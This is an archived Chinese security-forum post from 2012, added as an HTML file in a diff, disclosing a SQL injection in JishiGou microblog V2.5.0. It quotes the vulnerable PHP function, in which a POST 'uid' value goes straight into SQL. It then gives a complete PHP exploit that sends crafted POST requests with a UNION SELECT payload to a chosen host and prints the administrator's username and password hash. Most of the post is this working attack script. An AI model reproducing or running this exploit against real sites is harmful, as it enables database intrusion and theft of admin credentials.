@@ -1,0 +1,284 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>记事狗微博 V2.5.0 SQL Injection 注入漏洞</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>记事狗微博 V2.5.0 SQL Injection 注入漏洞</h1>
+
+<div class="meta">
+
+作者：godblack
+
+<br>
+
+发布时间：2012-06-18 18:29:24
+
+<br>
+
+浏览：4448
+
+&nbsp;&nbsp;
+
+评论：18
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">记事狗微博 V2.5.0 SQL Injection 注入漏洞</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2012-06-18 18:29:24</span>
+<span class="meta_comments"><a href="articles-20421.html#comments">18</a></span>
+                        <span class="meta_author"><a href="members-profile-4976.html" title="godblack" rel="author" class="article-meta-data"><i class="fa fa-user"></i>godblack</a></span>
+                        <span class="meta_eyes">4448</span>
+                        <span class="meta_thumbs_up">2</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+<font color="red">t00ls重开这么久了，大家都没响应下？等什么呢？还是都没兴趣讨论技术了？</font><br>
+<br>
+<br>
+记事狗是一套开源的PHP微博程序，其支持Web、手机、QQ机器人、站外分享等多种方式发布内容，并可通过QQ、微博秀、同步到新浪微博等方式传播内容，是业界领先的微博建站系统；记事狗微博集成了Ucenter模块，可与所有集成该模块的系统（比如Discuz、Ecshop等）进行无缝整合，完美实现用户同步注册、登陆、退出，同步上传头像，同步修改密码，让网站已有用户轻松使用。！<br>
+1<br>
+漏洞核心程序（/modules/ajax/topic.mod.php）：<div id="code0"><pre><code class="php">&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; function UserMenu()<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; extract($this-&gt;Get);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; extract($this-&gt;Post);<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$uids = $this-&gt;Post['uid'];//无任何过滤<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if($uids) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$buddysid = array();<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if(MEMBER_ID &gt; 0) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $sql = "select `buddyid` as `id`,`remark` from `".TABLE_PREFIX."buddys` where `uid`='".MEMBER_ID."' and `buddyid` = ".$uids;//直接入库<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $query = $this-&gt;DatabaseHandler-&gt;Query($sql);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; while ($row = $query-&gt;GetRow())<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$buddysid[$row['id']] = $row['id'];<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$remark_name = $row['remark'];<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; }<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; }<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $list_members = $this-&gt;TopicLogic-&gt;GetMember($uids,"`uid`,`ucuid`,`medal_id`,`username`,`nickname`,`face`,`fans_count`,`topic_count`,`validate`");<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $follow_html = $list_members[$uids]['follow_html'] = follow_html($uids,isset($buddysid[$uids]));<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$sql = "select `uid`,`touid` from `".TABLE_PREFIX."blacklist` where `touid`='{$uids}' and `uid` = '".MEMBER_ID."'";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $query = $this-&gt;DatabaseHandler-&gt;Query($sql);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $blackList = $query-&gt;GetRow();<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$sql = "select * from `".TABLE_PREFIX."user_tag_fields` where&nbsp;&nbsp;`uid` = '{$uids}'";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $query = $this-&gt;DatabaseHandler-&gt;Query($sql);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $usertag=$query-&gt;GetAll();<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; include($this-&gt;TemplateHandler-&gt;Template('topic_user_menu'));<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}</code></pre></div>调用：<div id="code1"><pre><code class="php">&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;case 'usermenu':<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$this-&gt;UserMenu();<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;break;</code></pre></div>Exp:<div id="code2"><pre><code class="php">&lt;?php<br>
+print_r('<br>
+--------------------------------------------------------------------------------<br>
+JishiGou 2.5.0&nbsp;&nbsp;"ajax" SQL injection/admin credentials disclosure exploit<br>
+BY godblack([url]https://www.t00ls.com/[/url])<br>
+--------------------------------------------------------------------------------<br>
+');<br>
+<br>
+if ($argc&lt;3) {<br>
+print_r('<br>
+--------------------------------------------------------------------------------<br>
+Usage: php '.$argv[0].' host path<br>
+host: target server (ip/hostname),without"http://"<br>
+path: path to JishiGou<br>
+Example:<br>
+php '.$argv[0].' localhost / <br>
+--------------------------------------------------------------------------------<br>
+');<br>
+die;<br>
+}<br>
+<br>
+function getrand($i)<br>
+{<br>
+ for($j=0;$j&lt;=$i-1;$j++)<br>
+ {<br>
+&nbsp;&nbsp;srand((double)microtime()*1000000);<br>
+&nbsp;&nbsp;$randname=rand(!$j ? 1: 0,9);<br>
+&nbsp;&nbsp;$randnum.=$randname;<br>
+ }<br>
+ return $randnum;<br>
+}<br>
+<br>
+function sendpacketii($packet)<br>
+{<br>
+global&nbsp;&nbsp;$host, $html;<br>
+$ock=fsockopen(gethostbyname($host),'80');<br>
+if (!$ock) {<br>
+echo 'No response from '.$host; die;<br>
+}<br>
+fputs($ock,$packet);<br>
+$html='';<br>
+while (!feof($ock)) {<br>
+$html.=fgets($ock);<br>
+}<br>
+fclose($ock);<br>
+}<br>
+<br>
+$host=$argv[1];<br>
+$path=$argv[2];<br>
+$cookie="JishiGou_ZDgwxL_auth=8743x%2FRUOVdWAQs4S1CRqZ%2FQ3ez0Xp9aEv4AQdkTHf9dropT9cyT0IYD6m%2FLNX%2BHI0dnZMWcePK7S5PylijS; JishiGou_ZDgwxL_sid=I6b932; JishiGou_ZDgwxL_login_credits=1300090380";<br>
+$useragent="Mozilla/4.0 (compatible; MSIE 7.0; Windows NT 5.1)";<br>
+<br>
+if (($path[0]&lt;&gt;'/') or ($path[strlen($path)-1]&lt;&gt;'/'))<br>
+{echo 'Error... check the path!'; die;}<br>
+<br>
+/*get&nbsp; &nbsp;$prefix*/<br>
+$data = "uid=-1%27";<br>
+$packet ="POST ".$path."/ajax.php?mod=topic&amp;code=usermenu HTTP/1.0\r\n";<br>
+$packet.="Host: ".$host."\r\n";<br>
+$packet.="Accept-Language: zh-cn\r\n";<br>
+$packet.="Content-Type: application/x-www-form-urlencoded\r\n";<br>
+$packet.="Content-Length: ".strlen($data)."\r\n";<br>
+$packet.="Cookie: ".$cookie."\r\n";<br>
+$packet.="Connection: Close\r\n\r\n";<br>
+$packet.=$data;<br>
+sendpacketii($packet);<br>
+if (eregi("in your SQL syntax",$html)){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$temp=explode("from `",$html);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if(isset($temp[1])){$temp2=explode("buddys",$temp[1]);}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if($temp2[0])<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$prefix=$temp2[0];<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;echo "[+]prefix -&gt; ".$prefix."\n";<br>
+}else{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;//echo $html;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;echo "[+]can't find prefix ,use jishigou_\n";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$prefix="jishigou_";<br>
+}<br>
+<br>
+echo "[~]exploting now,plz waiting\r\n";<br>
+<br>
+$data = "uid=-1/**/union/**/all/**/select/**/1,concat(username,0x7C0D0A,password)/**/from/**/".$prefix."members/**/where/**/uid=1";<br>
+$packet ="POST ".$path."/ajax.php?mod=topic&amp;code=usermenu HTTP/1.0\r\n";<br>
+$packet.="Host: ".$host."\r\n";<br>
+$packet.="Accept-Language: zh-cn\r\n";<br>
+$packet.="Content-Type: application/x-www-form-urlencoded\r\n";<br>
+$packet.="Content-Length: ".strlen($data)."\r\n";<br>
+$packet.="Cookie: ".$cookie."\r\n";<br>
+$packet.="Connection: Close\r\n\r\n";<br>
+$packet.=$data;<br>
+echo "\r\n";<br>
+echo $packet;<br>
+sendpacketii($packet);<br>
+if (eregi("&lt;!--\(\)",$html)){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;echo $packet;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;echo $html;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;die("Exploit failed...");<br>
+}else{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$pattern="/&lt;\!\-\-\((.*?)\)\s\-\-&gt;/si";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;preg_match($pattern,$html,$pg);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$result=explode("|",$pg[1]);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;print_r('<br>
+--------------------------------------------------------------------------------<br>
+[+]username -&gt; '.$result[0].'<br>
+[+]password(md5) -&gt; '.$result[1].'<br>
+--------------------------------------------------------------------------------<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;');<br>
+}<br>
+?&gt; </code></pre></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/49/76_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-4976.html"><span class="gif_csc" style="color: #9400D3; text-shadow: 2px 2px 5px #9400D3; font-weight: 800;">godblack</span></a><span class="posts">494篇文章</span><span class="posts">1209篇回复</span><span class="verify"><img src="/images/certification.png" alt="T00ls认证专家。" title="T00ls认证专家。"></span>
+        <p><span class="vcard author"><span class="fn">一个高尚的人，一个纯粹的人，一个有道德的人，一个脱离了低级趣味的人，一个有益于人民的人。</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
